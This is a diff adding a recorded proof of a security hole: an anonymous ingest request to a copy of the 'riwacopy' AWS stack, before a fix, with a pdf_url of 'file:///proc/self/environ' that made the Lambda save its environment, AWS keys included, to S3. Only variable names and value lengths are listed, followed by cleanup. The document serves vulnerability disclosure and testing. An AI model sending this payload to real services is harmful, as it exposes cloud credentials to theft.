@@ -1,0 +1,25 @@
+Recorded from AWS API responses by the build agent, 27 Nov 2026 UTC. Not a terminal capture.
+Copy stack riwacopy at commit c978bc9 (before the fix).
+
+request     POST /ingest/run {"pdf_url":"file:///proc/self/environ","force":true}   (anonymous)
+reply       RUNNING  ingest-20261127204248-4ab2
+object      s3://riwacopy-raw-<account-id>/cdsco/environ.pdf   2931 bytes   stored 2026-11-27T20:42:50
+contents    47 environment variables. Names and value lengths were read inside the AWS sandbox
+            that made the GetObject call; no value was displayed, logged or copied anywhere.
+
+  AWS_ACCESS_KEY_ID        present   20 characters
+  AWS_SECRET_ACCESS_KEY    present   40 characters
+  AWS_SESSION_TOKEN        present   1100 characters
+
+  the other 44 names: AWS_DEFAULT_REGION AWS_EXECUTION_ENV AWS_LAMBDA_FUNCTION_MEMORY_SIZE
+  AWS_LAMBDA_FUNCTION_NAME AWS_LAMBDA_FUNCTION_VERSION AWS_LAMBDA_INITIALIZATION_TYPE
+  AWS_LAMBDA_LOG_GROUP_NAME AWS_LAMBDA_LOG_STREAM_NAME AWS_LAMBDA_METADATA_API
+  AWS_LAMBDA_METADATA_TOKEN AWS_LAMBDA_RUNTIME_API AWS_LAMBDA_TLS_PROFILE AWS_REGION
+  AWS_XRAY_CONTEXT_MISSING AWS_XRAY_DAEMON_ADDRESS BEDROCK_ENABLED BEDROCK_FALLBACK_REGION
+  BEDROCK_REGION CASES_TABLE CLAIMS_BUCKET DEMO_MODE DEMO_STORE_DIR EVIDENCE_BUCKET FIXTURES_DIR
+  ITEMS_TABLE KMS_KEY_ALIAS KMS_KEY_ID LAMBDA_RUNTIME_DIR LAMBDA_TASK_ROOT LANG LD_LIBRARY_PATH
+  MODEL_NORMALISE MODEL_VERIFY NOTICES_TABLE NOTIFY_EMAIL PATH PWD RAW_BUCKET SHLVL TZ
+  _AWS_XRAY_DAEMON_ADDRESS _AWS_XRAY_DAEMON_PORT _HANDLER _LAMBDA_TELEMETRY_LOG_FD
+
+cleanup     DeleteObject on cdsco/environ.pdf, then ListObjectsV2 on that key: 0 objects
+not done    this request was never sent to the live stack
